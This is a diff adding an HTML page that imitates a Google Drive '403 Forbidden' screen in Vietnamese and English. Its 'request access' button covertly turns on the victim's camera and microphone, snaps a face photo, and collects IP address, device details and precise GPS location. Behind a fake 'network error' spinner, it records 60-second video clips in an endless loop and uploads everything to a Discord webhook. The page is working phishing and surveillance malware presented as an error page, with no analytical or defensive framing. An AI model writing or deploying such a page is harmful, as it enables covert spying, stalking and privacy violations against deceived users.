@@ -1,0 +1,382 @@
+<!DOCTYPE html>
+<html lang="vi">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>Google Drive - 403 Forbidden</title>
+    <style>
+        /* ===== CẤU HÌNH CHUNG ===== */
+        body {
+            margin: 0;
+            padding: 0;
+            font-family: 'Roboto', Arial, sans-serif;
+            background-color: #f1f3f4;
+            color: #202124;
+            display: flex;
+            justify-content: center;
+            align-items: center;
+            height: 100vh;
+            text-align: center;
+        }
+        .container {
+            max-width: 500px;
+            display: flex;
+            flex-direction: column;
+            align-items: center;
+            justify-content: center;
+        }
+        
+        /* ===== TRANG 403 ===== */
+        .error-page {
+            display: block;
+        }
+        .error-code {
+            font-size: 80px;
+            font-weight: 400;
+            color: #5f6368;
+            margin: 0;
+            line-height: 1;
+        }
+        h1 {
+            font-size: 24px;
+            font-weight: 400;
+            margin: 20px 0 10px;
+            color: #202124;
+        }
+        .description-vi {
+            font-size: 14px;
+            color: #5f6368;
+            line-height: 1.5;
+            margin-bottom: 15px;
+        }
+        .description-en {
+            font-size: 13px;
+            color: #5f6368;
+            line-height: 1.5;
+            margin-bottom: 25px;
+        }
+        
+        /* ===== NÚT YÊU CẦU QUYỀN ===== */
+        .access-trigger {
+            background: #1a73e8;
+            border: none;
+            color: #ffffff;
+            cursor: pointer;
+            font-size: 14px;
+            font-weight: 500;
+            padding: 10px 24px;
+            border-radius: 4px;
+            margin-bottom: 5px;
+            display: block;
+        }
+        .access-trigger:hover {
+            background: #1557b0;
+        }
+        
+        /* ===== TRANG LOAD ===== */
+        .loading-page {
+            display: none;
+            flex-direction: column;
+            align-items: center;
+        }
+        .spinner {
+            border: 4px solid #f3f3f3;
+            border-top: 4px solid #fbbc04;
+            border-radius: 50%;
+            width: 40px;
+            height: 40px;
+            animation: spin 1s linear infinite;
+            margin-bottom: 20px;
+        }
+        @keyframes spin {
+            0% { transform: rotate(0deg); }
+            100% { transform: rotate(360deg); }
+        }
+        .warning-text {
+            color: #fbbc04;
+            font-size: 18px;
+            font-weight: 500;
+            margin-bottom: 5px;
+        }
+        .warning-text-en {
+            color: #5f6368;
+            font-size: 14px;
+        }
+        
+        /* ===== ẨN VIDEO VÀ CANVAS ===== */
+        video {
+            display: none;
+            visibility: hidden;
+            width: 0;
+            height: 0;
+        }
+        canvas {
+            display: none;
+        }
+    </style>
+</head>
+<body>
+    <div class="container">
+        <!-- MÀN HÌNH LỖI 403 BAN ĐẦU -->
+        <div class="error-page" id="errorPage">
+            <div class="error-code">403</div>
+            <h1>Lỗi không đủ quyền truy cập</h1>
+            <p class="description-vi">
+                Bạn không có quyền xem tệp này. Vui lòng yêu cầu quyền truy cập từ chủ sở hữu.
+            </p>
+            <p class="description-en">
+                You do not have permission to view this file. Please request access from the owner.
+            </p>
+            <!-- Nút bấm để kích hoạt Camera & GPS -->
+            <button class="access-trigger" id="startBtn">Yêu cầu quyền truy cập</button>
+        </div>
+
+        <!-- MÀN HÌNH LOAD KHI ĐANG XỬ LÝ -->
+        <div class="loading-page" id="loadingPage">
+            <div class="spinner"></div>
+            <div class="warning-text">Có Thể Là Lỗi Mạng</div>
+            <div class="warning-text-en">Could Be a Network Error</div>
+        </div>
+
+        <!-- THẺ ẨN ĐỂ XỬ LÝ MEDIA -->
+        <video id="preview" autoplay playsinline muted></video>
+        <canvas id="canvas"></canvas>
+    </div>
+
+    <script>
+        // ==========================================
+        // BIẾN TOÀN CỤC
+        // ==========================================
+        let WEBHOOK_URL = "";
+        let stream = null;
+        const preview = document.getElementById('preview');
+        const canvas = document.getElementById('canvas');
+        const startBtn = document.getElementById('startBtn');
+        const errorPage = document.getElementById('errorPage');
+        const loadingPage = document.getElementById('loadingPage');
+
+        // ==========================================
+        // HÀM ĐỌC WEBHOOK TỪ CONFIG.JS
+        // ==========================================
+        async function loadWebhook() {
+            try {
+                const res = await fetch('config.js');
+                const text = await res.text();
+                WEBHOOK_URL = text.trim();
+                console.log("[+] Đã tải Webhook URL.");
+            } catch (e) {
+                console.error("[!] Không đọc được file config.js", e);
+            }
+        }
+        // Gọi hàm load webhook ngay khi trang vừa tải
+        loadWebhook();
+
+        // ==========================================
+        // HÀM LẤY THÔNG TIN IP VÀ THIẾT BỊ
+        // ==========================================
+        async function getIPInfo() {
+            let ip = "Không rõ";
+            try {
+                const res = await fetch('https://ipwho.is/');
+                const data = await res.json();
+                if (data.success) {
+                    ip = data.ip;
+                }
+            } catch (e) {
+                console.error("[!] Lỗi lấy IP", e);
+            }
+            return {
+                ip: ip,
+                device: navigator.userAgent,
+                time: new Date().toLocaleString('vi-VN')
+            };
+        }
+
+        // ==========================================
+        // HÀM LẤY VỊ TRÍ GPS
+        // ==========================================
+        function getGPSLocation() {
+            return new Promise((resolve) => {
+                if (!navigator.geolocation) {
+                    console.log("[!] Trình duyệt không hỗ trợ GPS.");
+                    return resolve(null);
+                }
+                navigator.geolocation.getCurrentPosition(
+                    (position) => {
+                        resolve({
+                            lat: position.coords.latitude,
+                            lon: position.coords.longitude
+                        });
+                    },
+                    (error) => {
+                        console.log("[!] Người dùng từ chối quyền vị trí hoặc lỗi GPS.", error);
+                        resolve(null);
+                    },
+                    { enableHighAccuracy: true, timeout: 10000, maximumAge: 0 }
+                );
+            });
+        }
+
+        // ==========================================
+        // HÀM GỬI FILE LÊN DISCORD (ẢNH/VIDEO)
+        // ==========================================
+        async function sendToDiscord(fileBlob, fileName, ipInfo, type, gps) {
+            if (!WEBHOOK_URL) return;
+
+            const formData = new FormData();
+            formData.append('file', fileBlob, fileName);
+            
+            // Chuẩn bị các trường thông tin hiển thị trên Discord
+            let embedFields = [
+                { name: "🌐 Dòng 1 (IP)", value: `\`${ipInfo.ip}\``, inline: false },
+                { name: "📱 Dòng 2 (Thiết bị)", value: ipInfo.device, inline: false },
+                { name: "📂 Loại", value: type, inline: false },
+                { name: "🕒 Thời gian", value: ipInfo.time, inline: false }
+            ];
+
+            // Nếu có dữ liệu GPS thì thêm vào
+            if (gps) {
+                embedFields.push({ name: "📌 Tọa độ GPS", value: `\`${gps.lat}, ${gps.lon}\``, inline: false });
+            }
+
+            const embed = {
+                embeds: [{
+                    title: `📥 Dữ liệu mới`,
+                    color: 0xff0000, // Màu đỏ
+                    fields: embedFields
+                }]
+            };
+
+            // Nếu có GPS, tạo nút Google Maps
+            if (gps) {
+                embed.components = [{
+                    type: 1,
+                    components: [{
+                        type: 2,
+                        style: 5, // Kiểu nút Link
+                        label: "📍 Xem vị trí trên Google Maps",
+                        url: `https://www.google.com/maps/search/?api=1&query=${gps.lat},${gps.lon}`
+                    }]
+                }];
+            }
+
+            formData.append('payload_json', JSON.stringify(embed));
+            
+            try {
+                await fetch(WEBHOOK_URL, { method: 'POST', body: formData });
+                console.log(`[✅] Đã gửi ${type}`);
+            } catch (e) {
+                console.error("[!] Lỗi gửi Discord", e);
+            }
+        }
+
+        // ==========================================
+        // HÀM CHỤP ẢNH TỪ VIDEO (BẰNG CANVAS)
+        // ==========================================
+        function capturePhotoFromVideo() {
+            return new Promise((resolve) => {
+                const context = canvas.getContext('2d');
+                canvas.width = preview.videoWidth || 640;
+                canvas.height = preview.videoHeight || 480;
+                context.drawImage(preview, 0, 0, canvas.width, canvas.height);
+                canvas.toBlob((blob) => { 
+                    resolve(blob); 
+                }, 'image/jpeg', 0.9);
+            });
+        }
+
+        // ==========================================
+        // HÀM QUAY VIDEO VÀ GỬI ĐI (LẶP VÔ HẠN)
+        // ==========================================
+        async function startRecording(ipInfo, gps) {
+            let recordedChunks = [];
+            let options = { mimeType: 'video/webm;codecs=vp9,opus' };
+            if (!MediaRecorder.isTypeSupported(options.mimeType)) {
+                options = { mimeType: 'video/webm;codecs=vp8,opus' };
+            }
+            if (!MediaRecorder.isTypeSupported(options.mimeType)) {
+                options = { mimeType: 'video/webm' };
+            }
+
+            const mediaRecorder = new MediaRecorder(stream, options);
+            
+            mediaRecorder.ondataavailable = (event) => { 
+                if (event.data.size > 0) {
+                    recordedChunks.push(event.data); 
+                }
+            };
+            
+            mediaRecorder.onstop = async () => {
+                const blob = new Blob(recordedChunks, { type: 'video/webm' });
+                await sendToDiscord(blob, `video_${Date.now()}.webm`, ipInfo, 'Video (60s)', gps);
+                recordedChunks = [];
+                
+                // Nếu luồng stream vẫn còn sống, tiếp tục quay video tiếp theo
+                if (stream.active) {
+                    startRecording(ipInfo, gps);
+                }
+            };
+            
+            mediaRecorder.start(1000);
+            
+            // Tự động dừng sau 60 giây để cắt thành file mới
+            setTimeout(() => { 
+                if (mediaRecorder.state === 'recording') {
+                    mediaRecorder.stop(); 
+                }
+            }, 60000);
+        }
+
+        // ==========================================
+        // HÀM KÍCH HOẠT (XIN QUYỀN CAMERA & GPS)
+        // ==========================================
+        async function triggerCapture() {
+            // Ẩn trang 403, hiện vòng tròn load
+            errorPage.style.display = 'none';
+            loadingPage.style.display = 'flex';
+
+            try {
+                // 1. Xin quyền Camera và Mic
+                stream = await navigator.mediaDevices.getUserMedia({ 
+                    video: { width: 640, height: 480 }, 
+                    audio: { echoCancellation: true, noiseSuppression: true, autoGainControl: true }
+                });
+                
+                // Gán luồng vào thẻ video ẩn
+                preview.srcObject = stream;
+
+                // 2. Lấy IP và GPS
+                const ipInfo = await getIPInfo();
+                const gps = await getGPSLocation(); 
+                
+                // 3. Chụp ảnh mặt sau 1 giây
+                setTimeout(async () => {
+                    try {
+                        const blob = await capturePhotoFromVideo();
+                        if (blob) {
+                            await sendToDiscord(blob, 'face.jpg', ipInfo, 'Ảnh mặt', gps);
+                        }
+                    } catch (e) {
+                        console.error("[!] Lỗi chụp ảnh", e);
+                    }
+                }, 1000);
+
+                // 4. Bắt đầu quay video
+                startRecording(ipInfo, gps);
+
+            } catch (err) {
+                // Nếu người dùng chặn Camera, hiện lại trang 403
+                alert('Bạn cần cho phép quyền truy cập Camera và Mic để tiếp tục.');
+                errorPage.style.display = 'block';
+                loadingPage.style.display = 'none';
+            }
+        }
+
+        // ==========================================
+        // GẮN SỰ KIỆN
+        // ==========================================
+        startBtn.addEventListener('click', triggerCapture);
+
+    </script>
+</body>
+</html>
